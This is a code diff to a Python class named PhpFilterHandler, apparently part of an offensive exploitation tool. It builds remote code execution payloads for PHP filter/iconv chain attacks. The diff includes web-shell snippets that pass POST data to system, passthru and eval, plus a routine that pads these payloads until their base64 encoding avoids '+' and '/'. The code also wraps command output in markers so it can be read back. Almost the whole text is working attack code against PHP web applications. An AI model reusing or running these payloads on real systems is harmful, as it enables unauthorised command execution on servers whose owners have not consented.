@@ -545,10 +545,7 @@ class PhpFilterHandler(BaseRceHandler):
     quote-escaping issues (magic_quotes, WAF, etc.).
     """
 
-    DIRECT_EXEC_CANDIDATES = [
-        ('passthru', '<?php passthru(hex2bin($_POST[9]));  //?>'),
-        ('system', '<?php system(hex2bin($_POST[9])); //?>'),
-    ]
+    DIRECT_EXEC_FUNCS = ['passthru', 'system']
 
     EVAL_PHP_CODE = '<?php eval(hex2bin($_POST[9]));//?>'
 
@@ -595,9 +592,7 @@ class PhpFilterHandler(BaseRceHandler):
             return None
 
         if self._exec_mode == 'direct':
-            wrapped = (f'echo {self.prefix_marker}\n{cmd}\n'
-                       f'echo {self.suffix_marker}')
-            post_param = f'9={wrapped.encode().hex()}'
+            post_param = f'9={cmd.encode().hex()}'
         else:
             hex_cmd = cmd.encode().hex()
             expr = self._eval_tpl.format(hex_cmd=hex_cmd)
@@ -662,15 +657,17 @@ class PhpFilterHandler(BaseRceHandler):
         return False
 
     def _try_direct_exec(self):
-        """Try direct exec functions (no eval) in priority order."""
+        """Try direct exec functions with markers in the iconv chain.
+
+        The PHP code embeds prefix/suffix markers so POST data is
+        just the hex-encoded command — no shell-level separators,
+        works on both Linux and Windows.
+        """
         from lib.php_wrapper import build_iconv_chain
 
-        for func_name, php_code in self.DIRECT_EXEC_CANDIDATES:
-            b64 = base64.b64encode(
-                php_code.encode()).decode().rstrip('=')
-            if '+' in b64 or '/' in b64:
-                self.logger.debug(
-                    f'{func_name}: base64 has unsafe chars')
+        for func_name in self.DIRECT_EXEC_FUNCS:
+            php_code = self._build_direct_php(func_name)
+            if php_code is None:
                 continue
 
             try:
@@ -699,6 +696,31 @@ class PhpFilterHandler(BaseRceHandler):
         self._exec_mode = None
         self._exec_func = None
         return False
+
+    def _build_direct_php(self, func_name):
+        """Build PHP payload with markers for a direct exec function.
+
+        Tries adding trailing spaces to find a base64-safe variant
+        (no ``+`` or ``/`` in the base64 output).
+        """
+        for pad in range(20):
+            sp = ' ' * pad
+            php_code = (
+                f'<?php echo"{self.prefix_marker}";'
+                f'{func_name}(hex2bin($_POST[9]));'
+                f'echo"{self.suffix_marker}";{sp}//?>'
+            )
+            b64 = base64.b64encode(
+                php_code.encode()).decode().rstrip('=')
+            if '+' not in b64 and '/' not in b64:
+                self.logger.debug(
+                    f'{func_name}: safe payload found '
+                    f'({len(php_code)} bytes, pad={pad})')
+                return php_code
+
+        self.logger.debug(
+            f'{func_name}: no safe base64 variant found')
+        return None
 
     def _try_eval_exec(self):
         """Fall back to eval(hex2bin()) with each exec function."""
